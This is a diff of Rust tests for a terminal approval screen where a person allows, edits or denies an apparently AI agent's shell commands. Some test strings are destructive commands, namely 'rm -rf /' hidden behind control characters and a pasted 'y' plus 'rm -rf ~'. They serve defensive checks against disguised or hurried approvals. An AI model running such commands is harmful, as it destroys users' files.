                 KeyEvent::new(KeyCode::Char('e'), KeyModifiers::NONE),
                 &mut app,
@@ -3752,7 +3818,7 @@ mod approval_card_tests {
             let text = rendered_text_at(&mut app, 60, VIEWPORT_ROWS);
             assert!(!app.card_fits && text.contains("cannot show"), "{text}");
             // The ordinary word still edits: `น้ำ` is painted as measured.
-            let mut app = app_with_pending("echo น้ำ");
+            let mut app = app_with_command("echo น้ำ");
             on_approval_key(
                 KeyEvent::new(KeyCode::Char('e'), KeyModifiers::NONE),
                 &mut app,
@@ -3790,24 +3856,24 @@ mod approval_card_tests {
             let key = |app: &mut App, code| {
                 on_approval_key(KeyEvent::new(code, KeyModifiers::NONE), app).unwrap()
             };
-            let mut app = app_with_pending("echo café 日本");
+            let mut app = app_with_command("echo café 日本");
             key(&mut app, KeyCode::Char('e'));
             rendered_text_at(&mut app, 60, VIEWPORT_ROWS);
             let why = app.refusal.clone().unwrap_or_default();
             assert!(why.contains("(⟨U+00E9⟩, ⟨U+65E5⟩, ⟨U+672C⟩)"), "{why}");
-            let mut app = app_with_pending("a\nb\nc");
+            let mut app = app_with_command("a\nb\nc");
             key(&mut app, KeyCode::Char('e'));
             app.input.insert("\nd\ne\nf\ng\nh");
             rendered_text_at(&mut app, 60, VIEWPORT_ROWS);
             let why = app.refusal.clone().unwrap_or_default();
             assert!(why.contains("join lines (; or &&)"), "{why}");
-            let mut app = app_with_pending(&"a".repeat(100));
+            let mut app = app_with_command(&"a".repeat(100));
             rendered_text_at(&mut app, 20, VIEWPORT_ROWS);
             assert!(app.refusal.as_deref().unwrap_or("").contains("too narrow"));
             rendered_text_at(&mut app, 60, 4);
             assert!(app.refusal.as_deref().unwrap_or("").contains("too short"));
             // A glyph the TUI draws, typed into a refused edit, is shown escaped.
-            let mut app = app_with_pending("echo ok");
+            let mut app = app_with_command("echo ok");
             key(&mut app, KeyCode::Char('e'));
             app.input.insert("│");
             let text = rendered_text_at(&mut app, 60, VIEWPORT_ROWS);
@@ -3815,15 +3881,14 @@ mod approval_card_tests {
         });
     }
 
-    /// #981: an edit cut to its window counts the lines above and below it, and a
-    /// sanitized seed is announced when `e` opens the edit.
+    /// #981: an edit cut to its window counts the lines above and below it.
     #[test]
-    fn edit_window_counts_hidden_lines_and_a_changed_seed_is_announced() {
+    fn edit_window_counts_hidden_lines() {
         with_ascii(false, || {
             let key = |app: &mut App, code| {
                 on_approval_key(KeyEvent::new(code, KeyModifiers::NONE), app).unwrap()
             };
-            let mut app = app_with_pending("l1\nl2\nl3\nl4\nl5\nl6\nl7\nl8\nl9\nl10");
+            let mut app = app_with_command("l1\nl2\nl3\nl4\nl5\nl6\nl7\nl8\nl9\nl10");
             key(&mut app, KeyCode::Char('e'));
             assert!(app.last_notice.is_none());
             // The cursor ends on l10: the window is l8..l10, seven lines above it.
@@ -3835,10 +3900,6 @@ mod approval_card_tests {
             assert_eq!(window_hint((0, 3)), "↓3 more lines · ");
             assert_eq!(window_hint((2, 3)), "↑2 ↓3 more lines · ");
             assert_eq!(window_hint((0, 0)), "");
-
-            let mut app = app_with_raw_pending("echo\tok");
-            key(&mut app, KeyCode::Char('e'));
-            assert_eq!(app.last_notice.as_deref(), Some(EDIT_SEED_NOTICE));
         });
     }
 
@@ -3857,7 +3918,7 @@ mod approval_card_tests {
                     .count()
             };
             // Card B replaces card A; neither ever fits (too narrow to read at 20 cols).
-            let mut app = app_with_pending(&"a".repeat(100));
+            let mut app = app_with_command(&"a".repeat(100));
             rendered_text_at(&mut app, 20, VIEWPORT_ROWS);
             key(&mut app, KeyCode::Char('y'));
             key(&mut app, KeyCode::Char('y'));
@@ -3867,7 +3928,7 @@ mod approval_card_tests {
             key(&mut app, KeyCode::Char('y'));
             assert_eq!(count(&app, "enlarge the terminal"), 2, "new card: again");
             // Edit: Enter refused, Esc, e, Enter refused again; then fixed and broken.
-            let mut app = app_with_pending(&"a".repeat(58));
+            let mut app = app_with_command(&"a".repeat(58));
             key(&mut app, KeyCode::Char('e'));
             rendered_text_at(&mut app, 60, VIEWPORT_ROWS);
             key(&mut app, KeyCode::Enter);
@@ -3890,16 +3951,6 @@ mod approval_card_tests {
         });
     }
 
-    /// A pending card built as `events` builds one from the wire: `action` raw,
-    /// `edit_seed` through `sanitize`.
-    fn app_with_raw_pending(raw: &str) -> App {
-        let mut app = app_with_pending(raw);
-        let appr = app.live.pending_approval.as_mut().unwrap();
-        appr.edit_seed = events::sanitize(raw.to_string());
-        appr.seed_changed = appr.edit_seed != appr.action;
-        app
-    }
-
     /// The raw action of #984: a tab, `\r\n`, a lone `\r`, an ANSI escape, VT and
     /// U+2028, each of which `sanitize` would change.
     const RAW_ACTION: &str = "printf 'a\tb'\r\necho ok\rrm -rf /\u{1b}[2J\u{b}x\u{2028}y";
@@ -3919,8 +3970,7 @@ mod approval_card_tests {
                     }
                 };
                 for (key, decision) in [('y', "allow"), ('a', "allow_session")] {
-                    let mut app = app_with_raw_pending(RAW_ACTION);
-                    assert!(app.live.pending_approval.as_ref().unwrap().seed_changed);
+                    let mut app = app_with_pending(RAW_ACTION);
                     let row1 = row_containing(&mut app, 120, "printf");
                     assert!(
                         row1.contains(&format!("printf 'a{}b'{}", e("0009"), e("000D"))),
@@ -4055,48 +4105,11 @@ mod approval_card_tests {
         }
     }
 
-    /// #984 + #987 R3: the edit starts from the sanitized seed (the edit refuses any
-    /// char that needs an escape), and `e` says exactly what was replaced with what.
-    #[test]
-    fn edit_of_a_raw_action_starts_from_the_sanitized_seed_and_names_the_replacements() {
-        with_ascii(false, || {
-            let mut app = app_with_raw_pending(RAW_ACTION);
-            on_approval_key(
-                KeyEvent::new(KeyCode::Char('e'), KeyModifiers::NONE),
-                &mut app,
-            )
-            .unwrap();
-            assert!(app.live.pending_approval.as_ref().unwrap().editing);
-            assert_eq!(
-                app.input.take(),
-                "printf 'a b'\necho ok\nrm -rf /[2J\nx\ny",
-                "tab → space, \\r\\n/\\r/VT/U+2028 → \\n, ESC removed"
-            );
-            // The full wording, written out here rather than read from the constant
-            // (#1006 AC r1), so a change to the notice must change this test too.
-            assert_eq!(
-                app.last_notice.as_deref(),
-                Some(
-                    "the edit starts from a cleaned copy of the agent's action: tabs became spaces; \\r, VT, FF, NEL, U+2028 and U+2029 became \\n line breaks; other control characters were removed (the card shows the original, escaped)"
-                )
-            );
-            // An action sanitize leaves alone gets no notice.
-            let mut app = app_with_raw_pending("echo ok");
-            on_approval_key(
-                KeyEvent::new(KeyCode::Char('e'), KeyModifiers::NONE),
-                &mut app,
-            )
-            .unwrap();
-            assert!(app.last_notice.is_none());
-            assert_eq!(app.input.take(), "echo ok");
-        });
-    }
-
     /// #984: a non-editable tool with a raw tab is allowable; `e` says allow or deny.
     #[test]
     fn non_editable_raw_action_offers_allow_and_deny() {
         with_ascii(false, || {
-            let mut app = app_with_raw_pending("a\tb");
+            let mut app = app_with_pending("a\tb");
             app.live.pending_approval.as_mut().unwrap().editable = false;
             let hint = row_containing(&mut app, 80, "allow");
             assert!(
@@ -4110,7 +4123,7 @@ mod approval_card_tests {
             .unwrap();
             assert_eq!(
                 app.last_notice.as_deref(),
-                Some("this tool's action cannot be edited: allow (y/a) or deny (n/d)")
+                Some("this action cannot be edited here: allow (y/a) or deny (n/d)")
             );
             on_approval_key(
                 KeyEvent::new(KeyCode::Char('y'), KeyModifiers::NONE),
@@ -4226,7 +4239,7 @@ mod approval_card_tests {
                 assert_eq!(cells(word), cells(&thai::display(word)), "{word}");
             }
             for (len, fits) in [(57, true), (58, false)] {
-                let mut app = app_with_pending(&"a".repeat(len));
+                let mut app = app_with_command(&"a".repeat(len));
                 on_approval_key(
                     KeyEvent::new(KeyCode::Char('e'), KeyModifiers::NONE),
                     &mut app,
@@ -4319,7 +4332,7 @@ mod approval_card_tests {
     #[test]
     fn paste_is_ignored_on_the_card_and_inserted_while_editing() {
         with_ascii(false, || {
-            let mut app = app_with_pending("echo ok");
+            let mut app = app_with_command("echo ok");
             on_paste(&mut app, "y\r\nrm -rf ~");
             assert!(app.input.is_empty(), "paste reached the hidden input box");
             assert_eq!(app.pending.len(), 1, "{:?}", app.pending);
@@ -6516,7 +6529,7 @@ mod bux_goldens {
     fn g_u5_paste_settle_notice() {
         let _g = events::display_test_lock();
         for (w, h) in SIZES {
-            let mut app = armed_card("rm -rf /tmp/bux", None);
+            let mut app = armed_card(&approval_card_tests::bash_action("rm -rf /tmp/bux"), None);
             key(&mut app, KeyCode::Char('e'), None);
             assert!(app
                 .live
@@ -7463,6 +7476,7 @@ mod panel_tests {
     /// V11: ctrl+t opens the panel in place of the input box, 1-4 choose a tab, Up and
     /// Down a row, Esc or ctrl+t closes it. The draft is kept, no other key edits it, and
     /// nothing is written to chela.
+    #[cfg(unix)] // off unix the panel starts no chela to read from
     #[test]
     fn ctrl_t_opens_tabs_switch_and_esc_closes() {
         let _g = events::display_test_lock();
@@ -7767,6 +7781,7 @@ mod panel_tests {
         at: (u16, u16),
         fail_query: bool,
         clears: usize,
+        off: Vec<String>,
     }
 
     impl Probe {
@@ -7778,6 +7793,7 @@ mod panel_tests {
                 at: (0, row),
                 fail_query: false,
                 clears: 0,
+                off: Vec::new(),
             }
         }
 
@@ -7805,7 +7821,10 @@ mod panel_tests {
                 let blank = vec![" ".to_string(); self.grid[0].len()];
                 match up {
                     true => {
-                        self.grid.remove(from);
+                        let gone = self.grid.remove(from);
+                        if from == 0 {
+                            self.off.push(gone.concat()); // a terminal keeps it in its scrollback
+                        }
                         self.grid.insert(to - 1, blank);
                     }
                     false => {
@@ -8029,6 +8048,81 @@ mod panel_tests {
         let mut fresh = inline(Probe::new(60, rows, row));
         fresh.draw(|f| draw(f, app)).unwrap();
         screen_of(&fresh)
+    }
+
+    /// #606: at any height, and at 10 rows where the viewport is the whole screen in particular,
+    /// rows written out after many turns leave the viewport as a fresh frame draws it (the input
+    /// box whole), and every row is on screen above it or in the scrollback, once and in order.
+    #[test]
+    fn rows_written_at_any_height_leave_the_input_box_whole() {
+        let _g = events::display_test_lock();
+        for rows in 7..=16u16 {
+            for width in [40u16, 60, 80, 120] {
+                for start in [0, rows - 1] {
+                    let mut app = app_with(START);
+                    let mut terminal = inline(Probe::new(width, rows, start));
+                    terminal.draw(|f| draw(f, &mut app)).unwrap();
+                    after_frame(&mut terminal, &mut app).unwrap();
+                    let mut want = Vec::new();
+                    for turn in 0..6 {
+                        for n in 0..=turn % 3 {
+                            let row = format!("turn {turn} row {n}");
+                            app.pending.push(vec![Span::raw(row.clone())]);
+                            want.push(row);
+                        }
+                        flush(&mut terminal, &mut app).unwrap();
+                        terminal.draw(|f| draw(f, &mut app)).unwrap();
+                        after_frame(&mut terminal, &mut app).unwrap();
+                    }
+                    let mut fresh = inline(Probe::new(width, rows, start));
+                    fresh.draw(|f| draw(f, &mut app)).unwrap();
+                    let at = fresh.get_frame().area().y;
+                    let screen = screen_of(&terminal);
+                    let top = usize::from(terminal.get_frame().area().y);
+                    let case = format!("{width}x{rows} from {start}: {screen:?}");
+                    let high = usize::from(rows.min(VIEWPORT_ROWS));
+                    let frame = &screen_of(&fresh)[usize::from(at)..][..high];
+                    assert_eq!(&screen[top..top + frame.len()], frame, "{case}");
+                    let off = terminal.backend().off.iter();
+                    let got: Vec<&str> = off
+                        .chain(&screen[..top])
+                        .map(|row| row.trim_end())
+                        .filter(|row| !row.is_empty())
+                        .collect();
+                    assert_eq!(got, want, "{case}");
+                }
+            }
+        }
+    }
+
+    /// #606: while a turn runs, no model name pushes the `/help` hint off an 80 column row.
+    #[test]
+    fn the_busy_footer_keeps_help_for_any_model_name() {
+        let _g = events::display_test_lock();
+        for len in [0, 1, 7, 14, 20, 31, 51, 200] {
+            for input_events in [true, false] {
+                let mut app = queue_tests::new_app(input_events);
+                app.live.model = "m".repeat(len);
+                app.live.busy = true;
+                for width in [80, 90, 100, 120] {
+                    let row = approval_card_tests::row_containing(&mut app, width, "chela-tui");
+                    for hint in ["· esc cancel ·", "· alt+enter steer ·", "· /help ·"] {
+                        assert!(row.contains(hint), "{len} at {width}: {row}");
+                    }
+                    assert!(row.ends_with("· ctrl+c×2 quit"), "{len} at {width}: {row}");
+                }
+            }
+        }
+        // The mode word gives way after the model name and before `ctrl+t work`.
+        let mut app = queue_tests::new_app(true);
+        app.live.model = "m".repeat(200);
+        app.live.busy = true;
+        let row = approval_card_tests::row_containing(&mut app, 96, "chela-tui");
+        assert!(row.contains("· ctrl+t work ·"), "{row}");
+        assert!(
+            !row.contains("· live ") && !row.contains("· replay "),
+            "{row}"
+        );
     }
 
     /// 514-16: at 11 rows the viewport has one row above it. A terminal takes the scroll region
@@ -8643,6 +8737,7 @@ mod panel_tests {
     }
 
     /// V12 for #469: the Tasks and MCP tabs as a whole screen, at both sizes.
+    #[cfg(unix)] // off unix the panel starts no chela to read from
     #[test]
     fn g_panel_tasks_and_mcp() {
         let _g = events::display_test_lock();
@@ -8672,6 +8767,7 @@ mod panel_tests {
 
     /// An answer that is an error is one red row and no list; a missing chela, as in
     /// every unit test here, is such an answer and never ends the UI.
+    #[cfg(unix)] // off unix the panel starts no chela to read from
     #[test]
     fn a_read_that_failed_is_one_red_row() {
         let _g = events::display_test_lock();
@@ -9080,7 +9176,7 @@ else echo "did $2 $3"; fi"#;
         on_tasks(&mut app);
         let list = "[tasks][list][--json][--limit][500]".to_string();
         let show = "[tasks][show][4][--json]".to_string();
-        let approve = format!("chela tasks approve 4 --expect-request {D}");
+        let approve = format!("chela tasks approve 4 --expect-request {D} --expect-point dispatch");
         key(&mut app, KeyCode::Char('y'), &mut Vec::new());
         assert!(asked(&app).is_none() && notices(&app).is_empty());
         approve_key(&mut app);
@@ -9096,11 +9192,12 @@ else echo "did $2 $3"; fi"#;
         // #527: the request it read, then the command that names that request.
         let row = |at: usize| rows[at].trim_end_matches('│').trim_end().to_string();
         assert_eq!(
-            row(6),
+            row(5),
             "│approve #4? dispatch request, asked by gate-1: needs a person",
             "{rows:?}"
         );
-        assert_eq!(row(7), format!("│run {approve}?"), "{rows:?}");
+        let run = format!("run {approve}?").replace(' ', "");
+        assert_eq!(inner(&rows, 6..8), run, "{rows:?}");
         assert_eq!(
             rows[9],
             "chela-tui · y runs it as you, outside the session's sandbox · any other key: no"
@@ -9131,7 +9228,7 @@ else echo "did $2 $3"; fi"#;
         let rows = viewport(&mut app, 100);
         assert_eq!(
             rows[6].trim_end_matches('│').trim_end(),
-            format!("│running {approve}")
+            format!("│running {}…", &approve[..approve.len() - "spatch".len()])
         );
         // While it runs: no other action is asked for, and `y` runs nothing more.
         for c in ['y', 'a', 'd', 'c', 'y'] {
@@ -9142,7 +9239,7 @@ else echo "did $2 $3"; fi"#;
         app.pending.clear();
         std::fs::remove_file(dir.join("chela.hold")).unwrap();
         settle(&mut app);
-        let ran = format!("[tasks][approve][4][--expect-request][{D}]");
+        let ran = format!("[tasks][approve][4][--expect-request][{D}][--expect-point][dispatch]");
         assert_eq!(
             runs(&dir)[3..],
             [show, ran, list],
@@ -9169,7 +9266,7 @@ else echo "did $2 $3"; fi"#;
                 '3',
                 0,
                 'a',
-                format!("[tasks][approve][6][--expect-request][{D}]"),
+                format!("[tasks][approve][6][--expect-request][{D}][--expect-point][dispatch]"),
             ),
             ('3', 1, 'd', format!("[tasks][deny][4]{deny}")),
             ('3', 2, 'c', format!("[tasks][cancel][5]{cancel}")),
@@ -9602,23 +9699,26 @@ else echo "did $2 $3"; fi"#;
         let rows = viewport(&mut app, 100);
         // #527: the mark stays on the task asked for, not on the place it was in.
         assert!(
-            rows[5].starts_with("│▸ #4") && !rows[4].contains('▸'),
+            rows[4].starts_with("│▸ #4") && !rows[3].contains('▸'),
             "{rows:?}"
         );
         // #527: the request of the task asked for, and the command that names it, take the last rows.
         assert!(
-            rows[6].starts_with("│approve #4? dispatch request"),
+            rows[5].starts_with("│approve #4? dispatch request"),
             "{rows:?}"
         );
-        let asks = format!("│run chela tasks approve 4 --expect-request {D}?  ");
-        assert!(rows[7].starts_with(&asks), "{rows:?}");
+        let asks =
+            format!("run chela tasks approve 4 --expect-request {D} --expect-point dispatch?");
+        assert_eq!(inner(&rows, 6..8), asks.replace(' ', ""), "{rows:?}");
         assert_eq!(asked(&app), Some((0, "4", true)));
         key(&mut app, KeyCode::Char('y'), &mut Vec::new());
         std::fs::write(dir.join("chela.tasks"), &moved).unwrap();
         settle(&mut app);
         assert_eq!(
             acts(&dir),
-            [format!("[tasks][approve][4][--expect-request][{D}]")]
+            [format!(
+                "[tasks][approve][4][--expect-request][{D}][--expect-point][dispatch]"
+            )]
         );
         // The row is gone or is not the same, with a frame in between and without one.
         for frame in [true, false] {
@@ -9984,9 +10084,10 @@ else echo "did $2 $3"; fi"#;
             earlier(&mut app, 20);
             let rows = frame(&mut app, 100);
             assert_eq!(asked(&app), Some((0, "4", true)), "{rows:?}");
-            assert!(rows[6].contains("approve #4? dispatch request"), "{rows:?}");
-            let asks = format!("run chela tasks approve 4 --expect-request {D}?");
-            assert!(rows[7].contains(&asks), "{rows:?}");
+            assert!(rows[5].contains("approve #4? dispatch request"), "{rows:?}");
+            let asks =
+                format!("run chela tasks approve 4 --expect-request {D} --expect-point dispatch?");
+            assert_eq!(inner(&rows, 6..8), asks.replace(' ', ""), "{rows:?}");
             earlier(&mut app, after);
             key(&mut app, KeyCode::Char('y'), &mut Vec::new());
             assert_eq!(app.live.work.acting.is_some(), runs, "{after}");
@@ -9995,7 +10096,9 @@ else echo "did $2 $3"; fi"#;
         settle(&mut app);
         assert_eq!(
             acts(&dir),
-            [format!("[tasks][approve][4][--expect-request][{D}]")]
+            [format!(
+                "[tasks][approve][4][--expect-request][{D}][--expect-point][dispatch]"
+            )]
         );
     }
 
@@ -10033,13 +10136,15 @@ else echo "did $2 $3"; fi"#;
             let marked: Vec<_> = rows.iter().filter(|row| row.starts_with("│▸")).collect();
             assert_eq!(marked.len(), 1, "{rows:?}");
             assert!(marked[0].starts_with(&format!("│▸ #{id} ")), "{rows:?}");
-            // #527: the request and the command that names it take two rows of the list.
-            assert_eq!(listed(&rows), 3, "{rows:?}");
+            // #527: the request and the command that names it take three rows of the list.
+            assert_eq!(listed(&rows), 2, "{rows:?}");
             let asks =
                 format!("│approve #{id}? dispatch request, asked by gate-1: needs a person  ");
-            assert!(rows[6].starts_with(&asks), "{rows:?}");
-            let asks = format!("│run chela tasks approve {id} --expect-request {D}?  ");
-            assert!(rows[7].starts_with(&asks), "{rows:?}");
+            assert!(rows[5].starts_with(&asks), "{rows:?}");
+            let asks = format!(
+                "run chela tasks approve {id} --expect-request {D} --expect-point dispatch?"
+            );
+            assert_eq!(inner(&rows, 6..8), asks.replace(' ', ""), "{rows:?}");
             assert!(rows[8].starts_with("└"), "{rows:?}");
             key(&mut app, KeyCode::Char('n'), &mut Vec::new());
             assert!(asked(&app).is_none() && app.panel.is_some());
@@ -10080,8 +10185,8 @@ else echo "did $2 $3"; fi"#;
         let ran = acts(&dir);
         assert!(!ran.is_empty() && ran.len() <= 4 - judged, "{ran:?}");
         assert!(
-            ran.iter()
-                .all(|run| *run == format!("[tasks][approve][4][--expect-request][{D}]")),
+            ran.iter().all(|run| *run
+                == format!("[tasks][approve][4][--expect-request][{D}][--expect-point][dispatch]")),
             "{ran:?}"
         );
     }
@@ -10374,6 +10479,8 @@ else echo "did $2 $3"; fi"#;
                     }
                     gate["approvable"] = true.into();
                     argv = format!("{argv} --expect-sha {}", ledger::tests::SHA);
+                } else {
+                    argv = format!("{argv} --expect-point dispatch");
                 }
                 let mut app = app_with(START);
                 approve_asked(&mut app, &gate.to_string());
@@ -10775,7 +10882,8 @@ else echo "did $2 $3"; fi"#;
             "by": "gate-1", "repeat": false })
         .to_string();
         let text = format!("{head}{reason}");
-        let run = format!("run chela tasks approve 4 --expect-request {D}?");
+        let run =
+            format!("run chela tasks approve 4 --expect-request {D} --expect-point dispatch?");
         let mut app = app_with(START);
         approve_asked(&mut app, &gate);
         let rows = viewport(&mut app, 60);
@@ -11289,7 +11397,7 @@ mod startup_tests {
     }
 
     /// T12: at 80 columns, idle, `/help` and `ctrl+j newline` stay for any model name, the
-    /// name itself gives way first; wider rows keep it. Busy keeps its own order.
+    /// name itself gives way first; wider rows keep it.
     #[test]
     fn the_model_name_gives_way_before_help_and_newline() {
         let _g = events::display_test_lock();
@@ -11312,9 +11420,10 @@ mod startup_tests {
             let wide = approval_card_tests::row_containing(&mut app, 140, "chela-tui");
             assert!(wide.contains(model) || model.len() > 30, "{model}: {wide}");
         }
+        // #606: busy, a wide row keeps both too; at 80 columns they give way before `/help`.
         app.live.model = "claude-opus-5-5".into();
         app.live.busy = true;
-        let busy = approval_card_tests::row_containing(&mut app, 80, "chela-tui");
+        let busy = approval_card_tests::row_containing(&mut app, 140, "chela-tui");
         assert!(
             busy.contains("claude-opus-5-5") && busy.contains("live"),
             "{busy}"
@@ -11355,7 +11464,7 @@ mod startup_tests {
     #[test]
     fn help_rows_wrap_at_words_and_follow_the_sandbox() {
         for width in [80u16, 100, 120] {
-            let rows = help_rows(false, width);
+            let rows = help_rows(false, false, width);
             assert!(
                 rows.iter().all(|r| cells(r) <= usize::from(width)),
                 "{width}"
@@ -11390,10 +11499,10 @@ mod startup_tests {
                 "{width}: {rows:?}"
             );
         }
-        let open = help_rows(false, 120).join(" ");
+        let open = help_rows(false, false, 120).join(" ");
         let open: Vec<&str> = open.split_whitespace().collect();
         assert!(open.join(" ").contains("--sandbox workspace-write"));
-        let boxed = help_rows(true, 120).join(" ");
+        let boxed = help_rows(true, false, 120).join(" ");
         assert!(
             !boxed.contains("--sandbox") && boxed.contains("--policy allow-all"),
             "{boxed}"
@@ -11433,12 +11542,41 @@ mod wire_tests {
         on_line(app, &event.to_string(), 200);
     }
 
+    /// One key after a pause in typing.
     fn key(app: &mut App, code: KeyCode, mods: KeyModifiers, out: &mut dyn Write) {
+        app.last_key = None;
         on_key(KeyEvent::new(code, mods), app, Some(out)).unwrap();
     }
 
     fn press(app: &mut App, c: char, out: &mut dyn Write) {
         key(app, KeyCode::Char(c), KeyModifiers::NONE, out);
+    }
+
+    /// The next key of someone who types without a pause.
+    fn typed(app: &mut App, text: &str, out: &mut dyn Write) {
+        app.last_key = Some(Instant::now());
+        for c in text.chars() {
+            let k = KeyEvent::new(KeyCode::Char(c), KeyModifiers::NONE);
+            on_key(k, app, Some(&mut *out)).unwrap();
+        }
+    }
+
+    /// The card on screen was drawn long ago.
+    fn settle(app: &mut App) {
+        app.card_fits = true;
+        let card = app.live.pending_approval.as_ref();
+        app.card_shown =
+            card.map(|card| (approval_key(card), Instant::now() - Duration::from_secs(1)));
+    }
+
+    fn request(id: &str, command: &str) -> Value {
+        json!({"type": "approval_request", "id": id, "tool": "bash",
+            "action": approval_card_tests::bash_action(command), "action_hash": "deadbeef",
+            "tier": "require_approval", "rule": "r1", "reason": "destructive"})
+    }
+
+    fn rejected(id: &str, reason: &str) -> Value {
+        json!({"type": "input_ack", "input_id": id, "status": "rejected", "reason": reason})
     }
 
     fn type_line(app: &mut App, line: &str, out: &mut dyn Write) {
@@ -11449,7 +11587,7 @@ mod wire_tests {
     /// A started session with the channel on; what it wrote so far is the `auth_init` line.
     fn wired() -> (App, Vec<u8>) {
         let mut app = approval_card_tests::app_with_pending("ls");
-        app.live.pending_approval = None;
+        (app.live.pending_approval, app.card_shown) = (None, None);
         let wire = wire::Wire::new(Box::new(SessionKey::generate().unwrap()));
         let mut out = Vec::new();
         wire.hello(&mut out).unwrap();
@@ -11467,19 +11605,9 @@ mod wire_tests {
     fn asked() -> (App, Vec<u8>) {
         let (mut app, out) = wired();
         feed(&mut app, json!({"type": "turn_start", "turn": 1}));
-        feed(
-            &mut app,
-            json!({"type": "approval_request", "id": "req1", "tool": "bash", "action": "ls",
-                "action_hash": "deadbeef", "tier": "require_approval", "rule": "r1",
-                "reason": "destructive"}),
-        );
+        feed(&mut app, request("req1", "ls"));
         app.pending.clear();
-        app.card_fits = true;
-        app.card_shown = app
-            .live
-            .pending_approval
-            .as_ref()
-            .map(|card| (approval_key(card), Instant::now() - Duration::from_secs(1)));
+        settle(&mut app);
         (app, out)
     }
 
@@ -11560,13 +11688,245 @@ mod wire_tests {
     fn an_edit_is_sent_with_its_command() {
         let _g = events::display_test_lock();
         let (mut app, mut out) = asked();
+        app.input.insert("my draft");
         press(&mut app, 'e', &mut out);
+        assert_eq!(
+            app.input.text(),
+            "ls",
+            "the command, not chela's action text"
+        );
         press(&mut app, 'a', &mut out);
         key(&mut app, KeyCode::Enter, KeyModifiers::NONE, &mut out);
         let sent = frames(&out);
         assert_eq!(sent.len(), 1);
         assert_eq!(sent[0].1["decision"], "edit");
         assert_eq!(sent[0].1["edited_command"], "lsa");
+        assert_eq!(app.input.text(), "my draft");
+        // Not taken: the card is back as a card, and the edit starts from what was typed.
+        feed(&mut app, rejected("t1", "malformed"));
+        assert!(!app.live.pending_approval.as_ref().unwrap().editing);
+        settle(&mut app);
+        press(&mut app, 'e', &mut out);
+        assert_eq!(app.input.text(), "lsa");
+    }
+
+    /// A-I1: a line typed when a card appears goes on over it and answers nothing; the card
+    /// takes a key after a pause.
+    #[test]
+    fn a_card_answers_only_after_a_pause_in_typing() {
+        let _g = events::display_test_lock();
+        for line in ["what about the tests", "deny any edit", "yes"] {
+            let (mut app, mut out) = asked();
+            typed(&mut app, line, &mut out);
+            assert!(frames(&out).is_empty(), "{line}: {}", text(&app));
+            assert!(!app.live.pending_approval.as_ref().unwrap().editing);
+            assert!(text(&app).contains(QUIET_FIRST), "{}", text(&app));
+            app.last_key = Instant::now().checked_sub(QUIET);
+            on_key(KeyEvent::from(KeyCode::Char('y')), &mut app, Some(&mut out)).unwrap();
+            assert_eq!(frames(&out).len(), 1);
+        }
+        // Drawn less than the pause ago, though past `ARM_DELAY`; and a paste is typing too.
+        for c in ['y', 'a', 'e', 'n', 'd'] {
+            let (mut app, mut out) = asked();
+            let shown = app.card_shown.as_mut().unwrap();
+            shown.1 = Instant::now() - ARM_DELAY;
+            press(&mut app, c, &mut out);
+            settle(&mut app);
+            on_paste(&mut app, "x");
+            on_key(KeyEvent::from(KeyCode::Char(c)), &mut app, Some(&mut out)).unwrap();
+            let card = app.live.pending_approval.as_ref();
+            assert!(card.is_some_and(|card| !card.editing) && frames(&out).is_empty());
+        }
+        // A card that does not fit is never armed, and can still be denied after the pause.
+        let (mut app, mut out) = asked();
+        (app.card_fits, app.card_shown) = (false, None);
+        typed(&mut app, "n", &mut out);
+        assert!(frames(&out).is_empty());
+        press(&mut app, 'n', &mut out);
+        assert_eq!(frames(&out)[0].1["decision"], "deny");
+    }
+
+    #[test]
+    fn a_chord_answers_nothing() {
+        let _g = events::display_test_lock();
+        for mods in [KeyModifiers::CONTROL, KeyModifiers::ALT] {
+            for c in ['y', 'a', 'e', 'n', 'd'] {
+                let (mut app, mut out) = asked();
+                key(&mut app, KeyCode::Char(c), mods, &mut out);
+                let card = app.live.pending_approval.as_ref();
+                assert!(card.is_some_and(|card| !card.editing), "{mods:?} {c}");
+                assert!(frames(&out).is_empty(), "{mods:?} {c}");
+            }
+        }
+    }
+
+    /// A card that comes back was not on screen: it is drawn and read again first.
+    #[test]
+    fn a_card_that_comes_back_is_armed_afresh() {
+        let _g = events::display_test_lock();
+        for draw in [false, true] {
+            let (mut app, mut out) = asked();
+            press(&mut app, 'n', &mut out);
+            feed(&mut app, rejected("t1", "action_mismatch"));
+            if draw {
+                approval_card_tests::row_containing(&mut app, 100, "approval needed");
+            }
+            press(&mut app, 'a', &mut out);
+            assert_eq!(frames(&out).len(), 1, "drawn: {draw}");
+            settle(&mut app);
+            press(&mut app, 'y', &mut out);
+            assert_eq!(frames(&out)[1].1["decision"], "allow");
+        }
+    }
+
+    /// The edit of one card is never taken over by the next: that is a card, armed afresh.
+    #[test]
+    fn a_card_replaced_under_an_edit_is_not_answered_by_the_typing() {
+        let _g = events::display_test_lock();
+        for cancelled in [false, true] {
+            let (mut app, mut out) = asked();
+            press(&mut app, 'e', &mut out);
+            typed(&mut app, " cle", &mut out);
+            if cancelled {
+                let gone = json!({"type": "approval_cancelled", "id": "req1", "reason": "timeout"});
+                feed(&mut app, gone);
+            }
+            // The same id and command: only that it is another card tells them apart.
+            feed(&mut app, request("req1", "ls"));
+            assert!(app.card_shown.is_none());
+            settle(&mut app);
+            typed(&mut app, "an all y\n", &mut out);
+            let card = app.live.pending_approval.as_ref();
+            assert!(card.is_some_and(|card| !card.editing) && frames(&out).is_empty());
+            assert_eq!(app.input.text(), "", "the edit went with its card");
+        }
+    }
+
+    /// A refusal that comes late brings back no card for a request that is over.
+    #[test]
+    fn a_late_refusal_of_a_closed_request_brings_no_card_back() {
+        let _g = events::display_test_lock();
+        for over in [
+            json!({"type": "approval_cancelled", "id": "req1", "reason": "timeout"}),
+            json!({"type": "turn_end", "stop_reason": "end_turn"}),
+        ] {
+            let (mut app, mut out) = asked();
+            press(&mut app, 'y', &mut out);
+            feed(&mut app, over);
+            feed(&mut app, rejected("t1", "malformed"));
+            assert!(app.live.pending_approval.is_none() && app.live.answered.is_none());
+        }
+        // Another request is up: it stays, and the row does not call the first one closed.
+        let (mut app, mut out) = asked();
+        press(&mut app, 'y', &mut out);
+        feed(&mut app, request("req2", "pwd"));
+        feed(&mut app, rejected("t1", "malformed"));
+        assert_eq!(
+            app.live.pending_approval.as_ref().unwrap().request_id,
+            "req2"
+        );
+        let rows = text(&app);
+        assert!(
+            rows.ends_with("malformed; another request is on screen"),
+            "{rows}"
+        );
+    }
+
+    /// B-I1: a plan is a card: y accepts every step, n or d rejects it, and nothing else answers.
+    #[test]
+    fn a_plan_is_accepted_whole_or_rejected() {
